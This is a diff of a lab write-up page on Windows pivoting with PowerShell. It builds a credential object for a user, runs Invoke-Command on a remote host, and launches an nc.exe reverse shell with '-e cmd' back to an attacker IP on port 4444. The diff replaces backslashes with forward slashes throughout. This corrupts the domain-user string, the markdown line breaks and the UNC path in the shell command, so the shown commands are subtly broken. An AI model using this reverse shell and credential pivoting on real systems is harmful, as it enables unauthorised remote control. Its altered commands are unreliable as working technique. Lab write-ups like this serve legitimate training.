@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Offensive security notes for Windows Pivoting (PowerShell), with practical
   commands, exploitation workflow, validation steps, and pentesting context.
@@ -42,7 +42,7 @@ hostname
 Next, we created a variable for the user `Chris` and another for the password using `ConvertTo-SecureString`:
 
 ```powershell
-$user = "Sniper\Chris"
+$user = "Sniper/Chris"
 ```
 
 ```powershell
@@ -55,7 +55,7 @@ So, we have created a `PSCredential` object to be able to execute commands at a 
 $cred = New-Object System.Management.Automation.PSCredential($user, $password)
 ```
 
-**Executing remote commands:**\
+**Executing remote commands:**/
 We have now used the following command to execute `whoami` remotely and validate the accesses:
 
 ```powershell
@@ -66,7 +66,7 @@ Invoke-Command -Credential $cred -ComputerName Sniper -ScriptBlock {whoami}
 
 <figure><img src="../../.gitbook/assets/{C164E196-15F9-47E9-8181-332E588D62FD}.png" alt=""><figcaption></figcaption></figure>
 
-**Reverse shell :**\
+**Reverse shell :**/
 To gain full access to the system, we set up a listener on port 4444:
 
 ```bash
@@ -77,7 +77,7 @@ Next, we ran a reverse shell using `nc.exe` from our SMB server:
 
 {% code overflow="wrap" %}
 ```powershell
-Invoke-Command -Credential $cred -ComputerName Sniper -ScriptBlock {\\10.10.14.3\share\nc.exe -e cmd 10.10.14.3 4444}
+Invoke-Command -Credential $cred -ComputerName Sniper -ScriptBlock {//10.10.14.3/share/nc.exe -e cmd 10.10.14.3 4444}
 ```
 {% endcode %}
 
